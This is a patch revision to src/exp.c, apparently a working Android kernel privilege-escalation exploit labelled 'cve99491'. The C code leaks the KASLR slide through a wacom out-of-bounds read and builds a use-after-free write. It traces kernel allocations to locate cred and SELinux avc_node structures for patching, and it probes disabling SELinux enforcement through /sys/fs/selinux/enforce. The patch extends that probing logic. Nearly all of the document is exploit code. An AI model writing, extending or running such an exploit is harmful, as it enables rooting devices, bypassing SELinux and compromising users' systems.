@@ -1,5 +1,5 @@
 ﻿diff --git a/src/exp.c b/src/exp.c
-index f1610b9..55eec22 100644
+index f1610b9..fe55ae8 100644
 --- a/src/exp.c
 +++ b/src/exp.c
 @@ -5,9 +5,8 @@
@@ -110,16 +110,39 @@ index f1610b9..55eec22 100644
                                  site, ptr);
                  }
                  if ((site & 0x1fffff) == CRED_SITE_LOW21)
-@@ -747,7 +758,7 @@ static unsigned long long trace_cred_ptr(const unsigned char *b, size_t n,
+@@ -747,11 +758,16 @@ static unsigned long long trace_cred_ptr(const unsigned char *b, size_t n,
  /* avc_alloc_node's kmem_cache_alloc returns at ...88aca00, so the
   * call-site low21 is 0xaca00.  A hit gives the freshly allocated
   * avc_node whose avd.allowed can then be patched. */
 -#define AVC_SITE_LOW21 0xaca00UL
 +#define AVC_SITE_LOW21 0xef924UL  /* 5.4 return PC after avc_alloc_node's kmem_cache_alloc */
++
++static int g_avc_hit_count;
++static unsigned long long g_avc_hit_ptrs[8];
  
  static unsigned long long trace_avc_ptr(const unsigned char *b, size_t n,
                                          int pid) {
-@@ -892,7 +903,7 @@ static void build_direct_uaf(unsigned char *buf, size_t len,
+     unsigned long long last = 0;
++    g_avc_hit_count = 0;
++    memset(g_avc_hit_ptrs, 0, sizeof(g_avc_hit_ptrs));
+     for (size_t base = 0; base + TR_PAGE <= n; base += TR_PAGE) {
+         unsigned long long commit = trace_u64(b, base + 8);
+         size_t o = base + 16, end = base + 16 + commit;
+@@ -787,8 +803,12 @@ static unsigned long long trace_avc_ptr(const unsigned char *b, size_t n,
+                 }
+                 site = trace_u64(b, p + 8);
+                 ptr = trace_u64(b, p + 16);
+-                if ((site & 0x1fffff) == AVC_SITE_LOW21)
++                if ((site & 0x1fffff) == AVC_SITE_LOW21) {
+                     last = ptr;
++                    if (g_avc_hit_count < 8)
++                        g_avc_hit_ptrs[g_avc_hit_count] = ptr;
++                    g_avc_hit_count++;
++                }
+             }
+             if (total < 4)
+                 break;
+@@ -892,7 +912,7 @@ static void build_direct_uaf(unsigned char *buf, size_t len,
       * eight zero bytes at vals[0] instead.  event@0x1f0 and grab@0x1f8
       * stay 0. */
      if (!syn_zero)
@@ -128,7 +151,7 @@ index f1610b9..55eec22 100644
      memcpy(buf + DEV_NUM_VALS, &num_vals, 4);
      memcpy(buf + DEV_MAX_VALS, &max_vals, 4);
      memcpy(buf + DEV_VALS, &vals_target, 8);
-@@ -962,6 +973,43 @@ static int direct_uaf_write_syn(unsigned long long target, long spray_n,
+@@ -962,6 +982,47 @@ static int direct_uaf_write_syn(unsigned long long target, long spray_n,
  
  #define CHILD_HELLO 0x9941cce1U
  
@@ -156,6 +179,10 @@ index f1610b9..55eec22 100644
 +    int32_t  open_ok, open_err, write_err;
 +    int32_t  enforce_before, enforce_after, fsuid;
 +    int32_t  restore_attempted, restore_ret, restore_err;
++    int32_t  hits_first, hits_second;
++    int32_t  write2_ret, write2_err;
++    uint64_t node_second;
++    uint64_t candidates[8];
 +};
 +
 +struct avc_grant_result {
@@ -172,7 +199,7 @@ index f1610b9..55eec22 100644
  /*
   * The parent leaves /data/local/tmp/ksu.cfg with "inline <slide> <syms>"
   * before releasing the child.  Everything after the credential patch
-@@ -1182,6 +1230,180 @@ static int wait_child_main(void) {
+@@ -1182,6 +1243,230 @@ static int wait_child_main(void) {
                  }
              }
              (void)!write(4, caps, sizeof(caps));
@@ -258,7 +285,13 @@ index f1610b9..55eec22 100644
 +            /* Non-patching AVC observation: the only deny-trigger is writing
 +             * "0" while currently enforcing. If that unexpectedly succeeds,
 +             * immediately write "1" back (the process that just passed the
-+             * check can also restore it). No avc_node bytes are modified. */
++             * check can also restore it). No avc_node bytes are modified.
++             *
++             * Improved identification: open the file BEFORE arming the trace,
++             * so only allocations made inside the write(2) call are collected.
++             * Enumerate every avc_alloc_node return for this pid. If denied,
++             * repeat the denied write under a fresh trace: a cached decision
++             * should return without allocating another node. */
 +            struct avc_probe_result ar;
 +            unsigned char *tb = malloc(TRACE_BUF_BYTES);
 +            memset(&ar, 0, sizeof(ar));
@@ -267,19 +300,28 @@ index f1610b9..55eec22 100644
 +            int acpu = sched_getcpu();
 +            if (acpu < 0)
 +                acpu = 0;
-+            trace_reset();
-+            trace_wr(TR_PATH "/tracing_on", "1");
 +            int af = open("/sys/fs/selinux/enforce", O_WRONLY | O_CLOEXEC);
 +            if (af < 0) {
 +                ar.open_err = errno;
 +            } else {
 +                ar.open_ok = 1;
++                trace_reset();
++                trace_wr(TR_PATH "/tracing_on", "1");
 +                errno = 0;
 +                ssize_t aw = write(af, "0", 1);
 +                ar.write_ret = (int64_t)aw;
 +                if (aw < 0)
 +                    ar.write_err = errno;
-+                close(af);
++                trace_wr(TR_PATH "/tracing_on", "0");
++                if (tb) {
++                    long tn = trace_read_cpu(acpu, tb, TRACE_BUF_BYTES);
++                    if (tn > 0) {
++                        ar.node = trace_avc_ptr(tb, (size_t)tn, (int)getpid());
++                        ar.hits_first = g_avc_hit_count;
++                        for (int q = 0; q < g_avc_hit_count && q < 8; q++)
++                            ar.candidates[q] = g_avc_hit_ptrs[q];
++                    }
++                }
 +                if (aw == 1) {
 +                    ar.restore_attempted = 1;
 +                    int rf = open("/sys/fs/selinux/enforce", O_WRONLY | O_CLOEXEC);
@@ -294,21 +336,56 @@ index f1610b9..55eec22 100644
 +                            ar.restore_err = errno;
 +                        close(rf);
 +                    }
++                } else {
++                    /* Second denied attempt, traced separately, to see if the
++                     * decision is cached (expect zero new avc_node allocs). */
++                    lseek(af, 0, SEEK_SET);
++                    trace_reset();
++                    trace_wr(TR_PATH "/tracing_on", "1");
++                    errno = 0;
++                    ssize_t aw2 = write(af, "0", 1);
++                    ar.write2_ret = (int32_t)aw2;
++                    if (aw2 < 0)
++                        ar.write2_err = errno;
++                    trace_wr(TR_PATH "/tracing_on", "0");
++                    if (tb) {
++                        long tn2 = trace_read_cpu(acpu, tb, TRACE_BUF_BYTES);
++                        if (tn2 > 0) {
++                            ar.node_second = trace_avc_ptr(tb, (size_t)tn2, (int)getpid());
++                            ar.hits_second = g_avc_hit_count;
++                        }
++                    }
++                    if (aw2 == 1) {
++                        ar.restore_attempted = 1;
++                        int rf = open("/sys/fs/selinux/enforce", O_WRONLY | O_CLOEXEC);
++                        if (rf < 0) {
++                            ar.restore_err = errno;
++                            ar.restore_ret = -1;
++                        } else {
++                            errno = 0;
++                            ssize_t rw = write(rf, "1", 1);
++                            ar.restore_ret = (int32_t)rw;
++                            if (rw < 0)
++                                ar.restore_err = errno;
++                            close(rf);
++                        }
++                    }
 +                }
++                close(af);
 +            }
-+            trace_wr(TR_PATH "/tracing_on", "0");
-+            if (tb) {
-+                long tn = trace_read_cpu(acpu, tb, TRACE_BUF_BYTES);
-+                if (ar.open_ok && tn > 0)
-+                    ar.node = trace_avc_ptr(tb, (size_t)tn, (int)getpid());
-+                free(tb);
-+            }
++            free(tb);
 +            ar.enforce_after = selinux_enforce_now();
 +            printf("[child] avc-probe open=%d open_err=%d write_ret=%lld write_err=%d fsuid=%d node=%#llx enforce_before=%d restore=%d/%d errno=%d enforce_after=%d\n",
 +                   ar.open_ok, ar.open_err, (long long)ar.write_ret, ar.write_err,
 +                   ar.fsuid, (unsigned long long)ar.node, ar.enforce_before,
 +                   ar.restore_attempted, ar.restore_ret, ar.restore_err,
 +                   ar.enforce_after);
++            printf("[child] avc-probe write-only trace first_hits=%d second_hits=%d write2_ret=%d write2_err=%d second_node=%#llx\n",
++                   ar.hits_first, ar.hits_second, ar.write2_ret, ar.write2_err,
++                   (unsigned long long)ar.node_second);
++            for (int q = 0; q < ar.hits_first && q < 8; q++)
++                printf("[child] avc-candidate-first[%d]=%#llx\n", q,
++                       (unsigned long long)ar.candidates[q]);
 +            (void)!write(4, &ar, sizeof(ar));
 +        } else if (c == 'G') {
 +            /* After the parent's single AVC flags write: try setenforce 0,
@@ -353,7 +430,7 @@ index f1610b9..55eec22 100644
          } else if (c == 'B') {
              /* Trigger the setenforce AVC check under the kmem trace and
               * report the new avc_node address.  The enforce file is
-@@ -1319,14 +1541,616 @@ static pid_t spawn_wait_child(int cpu, int *go_out, int *st_out) {
+@@ -1319,14 +1604,622 @@ static pid_t spawn_wait_child(int cpu, int *go_out, int *st_out) {
      return p;
  }
  
@@ -883,6 +960,12 @@ index f1610b9..55eec22 100644
 +                           ar.restore_ret, ar.restore_err);
 +                    printf("[*] avc-probe: candidate avc_node=%#llx (observed only; NOT patched)\n",
 +                           (unsigned long long)ar.node);
++                    printf("[*] avc-probe: write-only first trace hits=%d; second denied attempt hits=%d (write2_ret=%d errno=%d second_node=%#llx)\n",
++                           ar.hits_first, ar.hits_second, ar.write2_ret,
++                           ar.write2_err, (unsigned long long)ar.node_second);
++                    for (int q = 0; q < ar.hits_first && q < 8; q++)
++                        printf("[*] avc-probe: first-write candidate[%d]=%#llx\n",
++                               q, (unsigned long long)ar.candidates[q]);
 +                    if (ar.open_ok && ar.write_ret < 0 && ar.node &&
 +                        (ar.node >> 48) == 0xffff && ar.enforce_after == 1) {
 +                        printf("[+] AVC_PROBE_DENIED_NODE_FOUND: would-be setenforce denied with errno=%d; candidate node canonical; no flags changed\n",
@@ -976,7 +1059,7 @@ index f1610b9..55eec22 100644
          p);
  }
  
-@@ -1338,18 +2162,74 @@ int main(int argc, char **argv) {
+@@ -1338,18 +2231,74 @@ int main(int argc, char **argv) {
  
      long spray_n = 4096, spread_ms = 300;
      int cpu = 0;
@@ -1056,7 +1139,7 @@ index f1610b9..55eec22 100644
          else {
              usage(argv[0]);
              return 2;
-@@ -1357,20 +2237,34 @@ int main(int argc, char **argv) {
+@@ -1357,20 +2306,34 @@ int main(int argc, char **argv) {
      }
  
      printf("[*] spray=%ld spread=%ldms\n", spray_n, spread_ms);
@@ -1104,7 +1187,7 @@ index f1610b9..55eec22 100644
          static const char *logs[] = {
              "/data/local/tmp/cve99491.out",
              "/data/local/tmp/cve99491.exec.out",
-@@ -1386,11 +2280,15 @@ int main(int argc, char **argv) {
+@@ -1386,11 +2349,15 @@ int main(int argc, char **argv) {
                  close(lf);
              }
          }
@@ -1120,7 +1203,7 @@ index f1610b9..55eec22 100644
          CPU_ZERO(&set);
          CPU_SET(cpu, &set);
          if (sched_setaffinity(0, sizeof(set), &set) != 0) {
-@@ -1398,6 +2296,10 @@ int main(int argc, char **argv) {
+@@ -1398,6 +2365,10 @@ int main(int argc, char **argv) {
              return 1;
          }
      }
@@ -1131,7 +1214,7 @@ index f1610b9..55eec22 100644
  
      /* 1. KASLR: worker.func low/high through the wacom OOB read. */
      unsigned lo = 0, hi = 0;
-@@ -1406,7 +2308,9 @@ int main(int argc, char **argv) {
+@@ -1406,7 +2377,9 @@ int main(int argc, char **argv) {
      for (int a = 0; a < 4 && !leak_ok; a++) {
          if (a)
              usleep(200000);
@@ -1142,7 +1225,7 @@ index f1610b9..55eec22 100644
              leak_ok = 1;
      }
      if (!leak_ok) {
-@@ -1417,6 +2321,20 @@ int main(int argc, char **argv) {
+@@ -1417,6 +2390,20 @@ int main(int argc, char **argv) {
      unsigned long long slide = worker - SYM_UHID_WORKER;
  
      printf("[+] worker.func = %#llx  slide = %#llx\n", worker, slide);
@@ -1163,7 +1246,7 @@ index f1610b9..55eec22 100644
  
      /* 2. Trace window: the world-writable kmem/rss_stat trigger enables
       *    kmem_cache_alloc/kmalloc for the shell; the child's exec then
-@@ -1471,8 +2389,13 @@ int main(int argc, char **argv) {
+@@ -1471,8 +2458,13 @@ int main(int argc, char **argv) {
          if (n > 0) {
              (void)trace_cred_ptr(raw, n, (int)c);
              printf("[*] trace pairs=%d\n", g_npairs);
